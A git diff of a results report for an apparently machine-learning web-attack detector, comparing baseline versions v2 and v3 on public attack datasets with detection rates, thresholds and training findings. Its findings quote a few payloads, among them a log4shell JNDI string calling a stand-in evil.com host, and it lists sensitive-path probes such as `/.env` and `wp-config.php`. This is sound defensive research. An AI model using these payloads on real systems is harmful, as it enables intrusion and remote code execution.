@@ -1,7 +1,8 @@
-# Model results: baseline v1 and v2
+# Model results: baseline v1, v2 and v3
 
-Results of steps M1–M3 of the [model plan](model-plan.md), 3 December 2026. The numbers come
-from `data/processed/model/baseline-v{1,2}/manifest.json` and `.../eval/manifest.json`.
+Results of steps M1–M3 of the [model plan](model-plan.md): v1 and v2 on 3 December 2026, v3 on
+4 December 2026. The numbers come from `data/processed/model/baseline-v{1,2,3}/manifest.json`,
+`.../eval/manifest.json` and `data/processed/model/threshold-methods-v1/manifest.json`.
 
 ## How to read the tables
 
@@ -12,8 +13,157 @@ from `data/processed/model/baseline-v{1,2}/manifest.json` and `.../eval/manifest
   for example with the TUNA baseline. It is not a fair result.
 - Option A scores only the `User-Agent` header. Option B scores all headers except the fixed
   browser headers. Option C scores all headers.
+- v3 sets its thresholds with the "distinct" method: each distinct value of the
+  highest-scoring field counts once (see [Thresholds](#thresholds)).
+- **OR rule:** an alarm when the model or the sensitive-path rule (`scripts/path_rules.py`)
+  flags the request.
 
-## Summary (v2, option B)
+## Summary (v3, option C)
+
+From v3, option C (all headers) is the main result. The v2 column is option C of v2, so both
+columns score the same headers. Detection / false alarms at the validation threshold.
+
+| Test set | v2 C | v3 C | v3 C AUC (v2) | v3 C at 1% on the set (v2) | v3 B | v3 C OR rule |
+|---|---|---|---|---|---|---|
+| Injected test (81 open-appsec sites) | 96.5% / 0.09% | 99.1% / 0.2% | 0.999 (0.988) | – | 99.2% / 0.4% | – |
+| ModSec-WP | 78.4% / 0.04% | 91.9% / 0.4% | 0.977 (0.981) | 92.6% (84.4%) | 92.3% / 0.5% | 91.9% / 0.4% |
+| ECML/PKDD 2007 | 85.5% / 3.6% | 93.0% / 11.8% | 0.962 (0.944) | 76.8% (71.2%) | 90.0% / 11.8% | 93.1% / 14.1% |
+| SR-BH 2020, X-WAD labels | 33.2% / 0.2% | 73.5% / 3.9% | 0.894 (0.367) | 30.9% (33.2%) | 74.4% / 4.2% | 74.0% / 4.0% |
+| SR-BH 2020, original labels | 37.5% / 4.9% | 75.3% / 19.3% | 0.831 (0.456) | 12.1% (12.1%) | 76.2% / 19.6% | 75.9% / 19.4% |
+| ATRDF | 32.7% / 0% | 37.7% / 0.01% | 0.791 (0.664) | 38.8% (32.7%) | 38.0% / 0.2% | 37.7% / 0.01% |
+| CSIC 2010 | 15.2% / 0% | 19.4% / 0.02% | 0.610 (0.606) | 21.1% (21.2%) | 19.6% / 0.03% | 24.3% / 0.02% |
+| ModSecurity logs (attacks only, body logged) | 8.3% | 29.8% | – | – | 32.3% | 91.5% |
+
+Validation (option C, threshold 2.173): detection 98.61%, false alarms 0.45% on untouched
+requests and 0.43% on swap requests, AUC 0.9987. v2 option C: 96.31%, 0.35%, 0.23%, AUC 0.9858.
+
+Against the v2 main result (option B, [v2 summary](#v2-summary-option-b)), v3 option C finds
+more on every set: ModSec-WP 91.9% (80.3%), ECML 93.0% (87.7%), SR-BH X-WAD 73.5% (72.6%), ATRDF
+37.7% (34.2%), CSIC 19.4% (19.1%), ModSecurity logs 29.8% (14.9%), or 91.5% with the rule.
+
+Read the gains with care:
+
+- **One run is not enough to compare versions on the test sets.** A second v3 training with
+  almost the same data gave other test results (see [Two v3 runs](#two-v3-runs)).
+- Part of the gain comes with more false alarms: ECML 3.6% → 11.8%, the injected test 0.09% →
+  0.2%, ModSec-WP 0.04% → 0.4%.
+- The ranking (AUC) is better on every set except ModSec-WP (0.981 → 0.977). The largest gain
+  is SR-BH (0.367 → 0.894): `Accept: */*` broke option C of v2.
+- At 1% false alarms set on each test set, v3 is better on ModSec-WP (84.4% → 92.6%), ECML
+  (71.2% → 76.8%) and ATRDF (32.7% → 38.8%), worse on SR-BH (33.2% → 30.9%), and the same on
+  CSIC (21.2% → 21.1%).
+
+### Per attack type (option C, v2 → v3)
+
+| Test set | Types |
+|---|---|
+| SR-BH (X-WAD) | sqli 44.6% → 89.6%; cmdi 64.7% → 92.0%; crlf 7.2% → 82.4%; path-traversal 93.2% → 93.8%; other 3.2% → 18.6%; X-WAD rows 20.0% → 68.2% |
+| ECML/PKDD | ldapi 79.6% → 98.8%; sqli 82.0% → 92.2%; cmdi 69.1% → 77.7%; path-traversal 85.5% → 89.7%; ssi 91.3% → 94.3%; xpathi 97.1% → 100%; xss 97.4% → 99.8% |
+| ModSec-WP | other 0% → 99.1%; cmdi 19.2% → 48.4%; path-traversal 94.9% → 97.5%; sqli 94.0% → 95.7%; xss 82.3% → 83.2% |
+| ATRDF | cmdi 46.9% → 74.1%; sqli 43.1% → 52.8%; log4shell 0.06% → 1.7%; no change: xss 50.0%, path-traversal 100%, crlf and other about 0% |
+| ModSecurity logs | sqli 67.5% → 93.0%; cmdi 20.2% → 63.9%; xss 67.5% → 78.2%; path-traversal 74.2% → 75.4%; other (file probes) 2.9% → 22.5%, and 94.7% with the rule |
+
+### Thresholds
+
+False alarms on the 15,000 untouched validation requests, per option.
+
+| Model | Method | A | B | C | False alarms A / B / C |
+|---|---|---|---|---|---|
+| v2 | request (used) | 1.936 | 1.936 | 2.986 | 0.45% / 0.45% / 0.35% |
+| v2 | distinct | 2.890 | 2.950 | 3.900 | 0.36% / 0.35% / 0.02% |
+| v3 | request | 1.508 | 1.508 | 1.508 | 0.88% / 0.88% / 0.88% |
+| v3 | distinct (used) | 1.810 | 1.872 | 2.173 | 0.58% / 0.57% / 0.45% |
+
+- The thresholds of v2 and v3 are on different score scales, so compare only the false alarms.
+- A result below 1% with the request method means a tie: many requests have exactly the score of
+  the common value that set the threshold.
+- With the request method, v3 gets the same threshold for A, B and C (1.508): one value sets it
+  again. The distinct method avoids this.
+- At the distinct threshold, one common value is still above it: the cookie value `%2F` (31
+  requests, see change 7 below).
+
+## What each v3 change did
+
+The nine changes were trained together, so the effect of one change cannot be separated
+exactly. The table gives the measured signs.
+
+| # | Change | Result |
+|---|---|---|
+| 1 | Distinct threshold | Works: 0.45–0.58% request false alarms on validation, no tied threshold. For v2 it would have raised the thresholds (C 2.986 → 3.900), so it alone would not have fixed option C of v2 |
+| 2 | Option C as the main result | Works: `Accept: */*` gets −2.88 (v2 +2.99). Header attacks in the injected test 96.9% → 99.4%; SR-BH option C 33.2% → 73.5%. ATRDF log4shell is still missed (finding 2 below) |
+| 3 | Sensitive-path rule | Helps: ModSecurity logs 29.8% → 91.5% (file probes 94.7%), CSIC 19.4% → 24.3%. False alarms: 0% on open-appsec validation, CSIC and ATRDF; 0.01% ModSec-WP; 0.08% SR-BH (X-WAD); but 2.6% on ECML (finding 5) |
+| 4 | URL values in training | No effect on the target: the cookie value `http://www.example.com` gets 3.95 (v2 2.33). The added URL values are almost all `https://` (finding 1) |
+| 5 | Swap values in training | No problem seen: swap false alarms 0.43% against 0.45% on untouched validation requests. Not measured alone |
+| 6 | Type cap 25% | Probably helps: path traversal gets the factor 0.63, the rare types 2.55. cmdi and crlf rose on every set (SR-BH crlf 7.2% → 82.4%, ModSec-WP cmdi 19.2% → 48.4%, ATRDF cmdi 46.9% → 74.1%). Not measured alone |
+| 7 | Decoding passes and length | Not as planned: the weights are −0.89 (0 passes), −0.25 (1 pass) and −1.81 (2 passes). So a double-encoded attack gets no extra score (`%2527` 7.71, `'` 8.15), and one extra pass makes the cookie value `%2F` a false alarm (2.93). The length weight is +3.48 |
+| 8 | base64 | Works, but no gain: 37,975 decoded normal fields went into training, and the ATRDF pickle cookies give `builtins import os from collections import namedtuple`. The training data has no deserialization payloads, so this text gets −2.45 |
+| 9 | Grid | Small gain: 98.99% against 98.73% for the setting nearest to v2 (validation, 1% false alarms). The chosen weight sqrt(copies) gives a common normal value much more weight than 1 + ln(copies); this is probably what fixed `*/*` |
+
+## Two v3 runs
+
+v3 was trained two times. The first run used a training set with 18 fewer base64 fields (a bug,
+see [Problems](#problems-during-the-v3-run)). With 18 more fields, the seeded shuffle gives a
+completely different order of the training fields, so the second run is like a run with another
+random seed. The tables above are from the second run.
+
+| Result (option C) | Run 1 | Run 2 |
+|---|---|---|
+| Threshold | 1.497 | 2.173 |
+| Validation detection / false alarms | 98.45% / 0.67% | 98.61% / 0.45% |
+| ModSec-WP | 82.5% / 0.4% | 91.9% / 0.4% |
+| ModSec-WP "other" | 5.5% | 99.1% |
+| ECML/PKDD 2007 | 93.0% / 14.6% | 93.0% / 11.8% |
+| SR-BH 2020, X-WAD labels | 72.9% / 3.9% | 73.5% / 3.9% |
+| ATRDF | 34.8% / 0.01% | 37.7% / 0.01% |
+| ATRDF cmdi | 46.9% | 74.1% |
+| CSIC 2010 | 19.5% / 0.03% | 19.4% / 0.02% |
+
+Validation stays almost the same, but some test results change a lot. A group of similar
+attacks (for example the 1,892 ModSec-WP "other" requests) can sit near the threshold, so a small
+change of the model moves all of them. So a difference of a few points between two versions on
+one test set is not a reliable result. To compare versions well, train each version with several
+seeds and give the range.
+
+## v3 findings
+
+1. **`http://` is the problem, not URLs.** 383 of 400 sampled SR-BH false alarms (X-WAD
+   labels) are still the cookie `comment_author_url_<hash>=http://www.example.com` (3.95).
+   `https://www.example.com/` gets −1.48. Today's traffic uses `https://`; open-redirect and
+   file-inclusion payloads often use `http://`.
+2. **A long normal part hides a short payload.** The ATRDF log4shell values look like
+   `document${jndi:ldaphttps://<host>/uploads/<hash>.exe}` in `Sec-Fetch-Dest`. The payload
+   alone (`${jndi:ldap://evil.com/a}`) gets 4.55 (v2 1.84), but the ATRDF value gets −3.42: the
+   many n-grams of the URL look normal, and the row is scaled to length 1, so the few `${jndi:`
+   n-grams count little. Option C finds 1.7% of the ATRDF log4shell requests.
+3. **ECML false alarms rose to 11.8%** (option C), because the thresholds are lower. Most come
+   from synthetic ECML headers: `Cookie2: $Version="2"` (97 of 400 sampled false
+   alarms; 2.62, v2 0.96) and `Pragma` or `Cache-Control` values with quotes, such as `6='u'`.
+   ECML normal values are random strings (finding 9 of v2).
+4. **The ATRDF pickle cookies stay invisible** (change 8).
+5. **The path rule matches random ECML paths.** Its `db-dump` pattern matched 908 normal and
+   383 attack ECML requests (2.6% false alarms). On SR-BH it matched 356 requests with the
+   normal label (backup files, `.git`, config backups). Some of them may be scanner requests
+   that kept the normal label (finding 3 of v2).
+
+## Problems during the v3 run
+
+- **Out of memory.** The first v3 training (4 December, 02:28) stopped responding after pass 1.
+  The 4 worker processes started with "fork" after the data was loaded. Python touches its
+  objects, so each worker slowly made its own copy of the main process memory (1.5–2.6 GB
+  each). RAM (7.9 GB) and swap (2 GB) became full. The machine swapped for 11 hours, until the
+  kernel killed the training.
+- **Fix.** `ParallelTransform` now starts its workers with "forkserver", so a worker does not
+  copy the caller. The results do not change. Long steps run with a memory limit (see the
+  README).
+- **base64 tokens in a random order.** `base64_text` took the 3 longest base64 tokens of a value
+  from a Python set. Strings of the same length have no fixed order in a set (the hash of a
+  string changes in each process), so two builds gave different fields (37,957 against 37,943
+  decoded fields). Now equal lengths are sorted as text, and a test checks it. The training set
+  and the model were made again after the fix.
+- **Time and memory** (memory limit 6.2 GB): building the training set 9.5 minutes, 6.2 GB;
+  training 22 minutes, 6.2 GB of RAM and 1.3 GB of swap; evaluation 7 minutes, 2.3 GB.
+
+## v2 summary (option B)
 
 | Test set | Detection | False alarms | AUC | At 1% on the set |
 |---|---|---|---|---|
@@ -67,7 +217,7 @@ Option C is worse now, for a reason that can be fixed (finding 4 below).
 | ATRDF | path-traversal 100% | sqli 50.3%, xss 50.0%, cmdi 46.9%, log4shell 0%, crlf 0%, other 0% |
 | ModSecurity logs | sqli 89.1%, path-traversal 74.5%, xss 72.7% | cmdi 24.3%, other (file probes) 9.2% |
 
-## Findings
+## Findings (v2)
 
 1. **Short values caused false alarms in v1.** The value `/` (cookie `_landing_page=/`) and
    `=` got high scores. v2 does not score values with fewer than 3 characters, the same rule
@@ -108,13 +258,26 @@ Option C is worse now, for a reason that can be fixed (finding 4 below).
 10. **The injection controls passed.** Swap requests got 0.6% false alarms and untouched
     requests 0.45% (option B, validation). So the model did not learn the injection itself.
 
-## Next steps (v3 candidates)
+## The v3 candidates of v2
 
-| # | Change | For finding |
+| # | Change | For v2 finding | Status |
+|---|---|---|---|
+| 1 | Set the threshold so that one value cannot set it | 4 | Done in v3 (distinct threshold) |
+| 2 | More weight for common normal values, more passes, a tuned `alpha` (on validation only) | 4, 5 | Done in v3 (grid) |
+| 3 | Normal URL values in training | 5 | Done in v3, no effect: the problem is `http://` (v3 finding 1) |
+| 4 | Decode base64 values and score the decoded text too | 6 | Done in v3, no gain: no deserialization payloads in training |
+| 5 | A rule list for sensitive paths, reported apart from the model | 7 | Done in v3 |
+| 6 | A stronger model | all | Not done |
+
+## Open problems after v3
+
+| Problem | Where | Measured |
 |---|---|---|
-| 1 | Set the threshold so that one value cannot set it: for example, count each distinct (location, value) once, or cap its share of the validation requests | 4 |
-| 2 | Give common normal values more weight, or more training passes and a tuned `alpha` (on validation only) | 4, 5 |
-| 3 | Add normal URL values to training: URLs in cookies, parameters and the Referer | 5 |
-| 4 | Decode base64 when a value is base64, and score the decoded text too | 6 |
-| 5 | A small rule list for sensitive paths (`/.env`, `/.git/`, `wp-config.php`, …), reported apart from the model | 7 |
-| 6 | A stronger model: hand features (special characters, decoding depth, entropy) with gradient boosting, or a small character CNN | all |
+| False alarms on random synthetic values and headers | ECML | 11.8% (option C) |
+| `http://` URL values look like attacks | SR-BH | 383 of 400 sampled false alarms |
+| A short payload inside a long normal value | ATRDF log4shell | 1.7% found |
+| No deserialization payloads in training | ATRDF cookies ("other") | 0% found |
+| The decoding-pass feature does not mark double encoding as suspect | Validation | `%2F` cookie false alarms |
+| The path rule pattern `db-dump` matches random paths | ECML | 2.6% false alarms |
+| Bad values with no attack text | CSIC | AUC 0.610 |
+| Test results change between training runs | All test sets | ModSec-WP 82.5% or 91.9% |
